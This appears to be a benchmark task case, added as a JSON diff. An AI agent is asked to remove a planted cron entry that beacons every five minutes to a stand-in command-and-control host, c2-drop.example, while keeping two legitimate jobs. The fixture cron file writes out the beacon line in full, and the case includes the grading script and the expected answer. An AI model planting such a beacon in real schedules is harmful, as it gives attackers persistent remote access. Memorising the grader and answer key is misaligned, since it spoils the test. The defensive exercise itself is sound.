@@ -1,0 +1,117 @@
+{
+  "schema_version": "1.0.0",
+  "id": "sec-cron-reverse-beacon-removal",
+  "provenance": {
+    "domain": "cybersecurity",
+    "failure_pattern": "persistence_cron",
+    "inspiration_url": "https://attack.mitre.org/techniques/T1053/003/",
+    "retrieved": "2026-12-14"
+  },
+  "case": {
+    "title": "Periodic C2 beacon planted in application cron schedule",
+    "description": "EDR flagged outbound HTTP beacons every 5 minutes to c2-drop.example originating from a rogue telemetry-sync entry in schedules/service.cron.",
+    "prior_turns": [
+      {
+        "role": "user",
+        "text": "EDR alerted on periodic beacons to c2-drop.example from app-07. Inspect logs/edr-alert.log and schedules/service.cron."
+      }
+    ],
+    "memory": [
+      "db-snapshot (daily 02:00) and metrics-rollup (hourly) are legitimate jobs and must remain.",
+      "telemetry-sync calling c2-drop.example is unauthorized persistence and must be removed."
+    ]
+  },
+  "workspace": [
+    {
+      "path": "schedules/service.cron",
+      "content": "0 2 * * * /usr/local/bin/db-snapshot\n0 * * * * /usr/local/bin/metrics-rollup\n*/5 * * * * /usr/local/bin/telemetry-sync --beacon https://c2-drop.example/checkin\n"
+    },
+    {
+      "path": "logs/edr-alert.log",
+      "content": "2026-12-14T03:05:00Z ALERT outbound beacon blocked to c2-drop.example (source=schedules/service.cron job=telemetry-sync)\n2026-12-14T03:10:00Z ALERT repeat beacon attempt from telemetry-sync\n"
+    },
+    {
+      "path": "check.sh",
+      "content": "#!/bin/sh\nif grep -q '/usr/local/bin/db-snapshot' schedules/service.cron 2>/dev/null && grep -q '/usr/local/bin/metrics-rollup' schedules/service.cron 2>/dev/null && ! grep -q 'c2-drop.example' schedules/service.cron 2>/dev/null && ! grep -q 'telemetry-sync' schedules/service.cron 2>/dev/null; then\n  echo \"cron persistence removed\"\n  exit 0\nfi\necho \"rogue beacon still scheduled or legitimate job missing\"\nexit 1\n"
+    }
+  ],
+  "user_message": "EDR detected periodic C2 beacons to c2-drop.example. Review logs/edr-alert.log and remove the unauthorized persistence entry from schedules/service.cron while keeping db-snapshot and metrics-rollup scheduled.",
+  "objective": {
+    "goal": "Remove the rogue telemetry-sync beacon entry from schedules/service.cron while preserving db-snapshot and metrics-rollup.",
+    "file_state": [
+      {
+        "path": "schedules/service.cron",
+        "contains": [
+          "/usr/local/bin/db-snapshot",
+          "/usr/local/bin/metrics-rollup"
+        ],
+        "not_contains": [
+          "telemetry-sync",
+          "c2-drop.example"
+        ]
+      }
+    ],
+    "governed_probe": {
+      "command": "sh",
+      "args": [
+        "./check.sh"
+      ]
+    },
+    "answer_concepts": {
+      "required": [
+        "telemetry-sync",
+        "c2-drop.example"
+      ]
+    }
+  },
+  "canary": [
+    "logs/edr-alert.log",
+    "check.sh"
+  ],
+  "budget": {
+    "tool_turn_limit": 12,
+    "wall_clock_limit_ms": 600000
+  },
+  "labels": {
+    "memory_facts": [
+      "telemetry-sync"
+    ],
+    "title_concepts": [
+      "cron",
+      "beacon"
+    ]
+  },
+  "required_concepts": [
+    "cron",
+    "persistence"
+  ],
+  "gold_evidence_references": [
+    {
+      "reference_id": "ref-edr-beacon-log",
+      "description": "EDR alert naming c2-drop.example",
+      "target_resource": "logs/edr-alert.log",
+      "expected_content": "c2-drop.example"
+    },
+    {
+      "reference_id": "ref-service-cron",
+      "description": "Cron schedule containing rogue beacon",
+      "target_resource": "schedules/service.cron",
+      "expected_content": "telemetry-sync"
+    }
+  ],
+  "follow_ups": [
+    {
+      "id": "cron-legit-jobs-followup",
+      "description": "Confirm legitimate scheduled jobs",
+      "trigger_terms": [
+        [
+          "db-snapshot",
+          "metrics-rollup",
+          "telemetry",
+          "beacon"
+        ]
+      ],
+      "response_text": "Keep db-snapshot and metrics-rollup; delete the telemetry-sync beacon line."
+    }
+  ]
+}
